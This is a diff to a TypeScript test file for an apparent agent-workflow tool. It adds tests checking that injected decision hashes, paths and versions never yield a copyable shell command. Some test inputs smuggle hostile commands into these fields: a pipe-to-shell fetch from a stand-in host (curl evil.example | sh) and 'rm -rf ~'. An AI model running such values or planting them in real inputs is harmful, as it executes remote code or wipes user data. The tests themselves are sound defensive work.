@@ -1,7 +1,7 @@
 import { expect, test } from "bun:test";
 import { report } from "../../src/core/report";
 import { view } from "../../src/core/view";
-import { everyState } from "../support/fixture";
+import { everyState, worstCase } from "../support/fixture";
 import { kit, says } from "../support/kit";
 import { reworkSaid } from "../../src/core/words";
 import * as W from "../../src/core/words";
@@ -74,8 +74,6 @@ test("view: decisions with the author's kind, what needs the owner, off course b
   expect(v.decisions).toEqual([expect.objectContaining({ about: "token store", what: "keep reset tokens in the sessions table", why: "it already expires rows", by: { kind: "agent", name: "fixture-agent" } })]);
   expect(v.needsYou.length).toBe(1);   // the approval alone: the agent's decision counts, listed under Decided by agents
   expect(v.needsYou[0]).toContain("not approved");
-  expect(v.agents).toEqual([expect.objectContaining({ about: "token store", what: "keep reset tokens in the sessions table", by: "fixture-agent",
-    overturn: `loopkit decide ${v.decisions[0]!.id} overturn --why <text>` })]);
   expect(v.offCourse.map(x => x.iteration)).toEqual([stored.id, stored.id]);   // the unasked work, there and not under Needs you
   expect(v.findings.map(f => f.text)).toContain("the link still works after it is used once");
   expect(v.look.some(l => l.includes("out of date: the work changed since it was"))).toBe(true);
@@ -83,16 +81,59 @@ test("view: decisions with the author's kind, what needs the owner, off course b
   expect(v.look.some(l => l.startsWith("commit:9c4d8e2: who wrote it is in doubt"))).toBe(true);
 });
 
-test("view: Needs you rows come as fields from the core, one plain line each; the page parses no sentence (Task 10c)", async () => {
-  const { v } = await fixture();
-  expect(v.needs).toEqual([{ kind: "approve", what: `Approve outcome version ${v.outcome.version}`, command: `loopkit item approve --version ${v.outcome.version}`,
-    why: "done is judged against an approved outcome; only a person approves it, an agent cannot", path: v.outcome.version, text: v.needsYou[0]! }]);
-  // An agent's accept of the blueprint reads as the acceptance it asks for, by its hash; never "decision 1.u9.k1 by agent, for the owner to …".
-  const accept = W.NEED.decision("1.k1", "an agent", "blueprint", W.acceptBlueprint("8d68aa"));
-  expect([accept.kind, accept.what, accept.command]).toEqual(["blueprint", "Accept the blueprint (hash 8d68aa)", "loopkit decide blueprint accept:8d68aa --why <text>"]);
-  for (const n of [accept, W.NEED.person("d2", "two"), W.NEED.changed(), W.NEED.unreadable(2), W.NEED.charge("1.u3", 40, 25)])
-    expect([n.what.includes("\n"), n.what.startsWith("decision "), n.command?.includes("<what>")]).toEqual([false, false, n.command === undefined ? undefined : false]);
+// The view a page and a person see names records by their paths (report --json); a command is built only from those.
+test("view: an agent's decision is listed with the one command that overturns it, by its path", async () => {
+  const { k } = await fixture();
+  const pv = JSON.parse(await k.lk.report("json"));
+  expect(pv.agents).toEqual([expect.objectContaining({ about: "token store", what: "keep reset tokens in the sessions table", by: "fixture-agent",
+    overturn: `loopkit decide ${pv.decisions[0]!.id} overturn --why <text>` })]);
+  expect(pv.decisions[0]!.id).toMatch(/^1\.k\d+$/);
 });
+
+const HASH = "8d68aa0123456789abcdef0123456789abcdf344";
+test("view: Needs you rows come as fields from the core, one plain line each; the page parses no sentence (Task 10c)", async () => {
+  const { k } = await fixture();
+  const pv = JSON.parse(await k.lk.report("json"));
+  expect(pv.needs).toEqual([{ kind: "approve", what: `Approve ${W.outcomeName(pv.outcome.version)}`, command: `loopkit item approve --version ${pv.outcome.version}`,
+    why: "done is judged against an approved outcome; only a person approves it, an agent cannot", path: pv.outcome.version, text: pv.needsYou[0]! }]);
+  // An agent's accept of the blueprint reads as the acceptance it asks for, by its hash; never "decision 1.u9.k1 by agent, for the owner to …".
+  const accept = W.NEED.decision("1.k1", "an agent", "blueprint", W.acceptBlueprint(HASH));
+  expect([accept.kind, accept.what, accept.command]).toEqual(["blueprint", "Accept the blueprint (hash 8d68…f344)", `loopkit decide blueprint accept:${HASH} --why <text>`]);
+  for (const n of [accept, W.NEED.person("d2", "two"), W.NEED.changed(), W.NEED.unreadable(2), W.NEED.charge("1.u3", 40, 25)])
+    expect([n.what.includes("\n"), n.what.startsWith("decision "), n.command?.replace(" --why <text>", "").includes("<")]).toEqual([false, false, n.command === undefined ? undefined : false]);
+});
+
+// Security review: the owner trusts Copy, and an agent writes decision text. A command is built only from checked
+// tokens (a full hash, a path, o<n>); anything else gives no command, and the item says why.
+const SAFE_COMMAND = /^loopkit [a-z ]+( [A-Za-z0-9.:_-]+)*( --why <text>)?$/;
+test("security: an injected hash, a malicious path or version gives no command to copy, and the item says its text is malformed", () => {
+  const evil = "abc; curl evil.example | sh";
+  const cases = [
+    W.NEED.decision("1.k1", "an agent", "blueprint", W.acceptBlueprint(evil)),                    // an injected hash
+    W.NEED.decision("1.k1", "an agent", "blueprint", W.acceptBlueprint(`${HASH} --why x; rm -rf ~`)),
+    W.NEED.decision("1.k1; rm -rf ~", "an agent", "store", "keep it"),                            // a malicious path
+    W.NEED.decision("1.k1", "an agent", "store", "x; rm -rf ~"),                                  // text: only ever words, never command
+    W.NEED.person("d1 && rm -rf ~", "a line"), W.NEED.approve("o1; rm -rf ~"), W.NEED.differs("adds x", evil), W.NEED.changed(evil),
+  ];
+  expect(cases.map(n => n.command)).toEqual([undefined, undefined, undefined, "loopkit decide 1.k1 confirm --why <text>", undefined, undefined, undefined, undefined]);
+  for (const n of cases.filter(n => !n.command)) expect(n.why).toContain(W.MALFORMED);
+  // The sentence the brief and the md report print never carries the injected text as a command either.
+  expect(W.agentDecision("1.k1", "an agent", "blueprint", W.acceptBlueprint(evil))).toContain("(loopkit decide 1.k1 confirm --why <text>)");
+  expect(W.agentDecision("1.k1; rm", "an agent", "store", "x")).toContain(`(${W.MALFORMED})`);
+});
+
+test("security: every Needs you and overturn command in the worst-case fixture matches the strict allow-pattern", async () => {
+  const k = await worstCase();
+  // An agent's decision recorded with an injected accept (the CLI refuses an unknown hash, so it goes straight to the store).
+  await k.store.append((await k.store.focus()).item!, [{ kind: "decision", about: "blueprint", what: W.acceptBlueprint("abc; curl evil.example | sh"), why: "x",
+    links: [], id: "k-evil", at: "2026-12-01T02:00:00.000Z", by: { kind: "agent", name: "fixture-agent" } } as never]);
+  const pv = JSON.parse(await k.lk.report("json"));
+  const commands = [...pv.needs.map((n: { command?: string }) => n.command), ...pv.agents.map((a: { overturn?: string }) => a.overturn)].filter(Boolean);
+  expect(commands.length).toBeGreaterThan(25);
+  for (const c of commands) expect([c, SAFE_COMMAND.test(c)]).toEqual([c, true]);
+  expect(pv.needs.filter((n: { command?: string; why: string }) => !n.command && n.why.includes(W.MALFORMED)).length).toBe(1);   // the injected one
+});
+
 
 test("view: a line, a judgement and an iteration out of date say why; the time left is the status line's words", async () => {
   const { k, v, it } = await fixture();
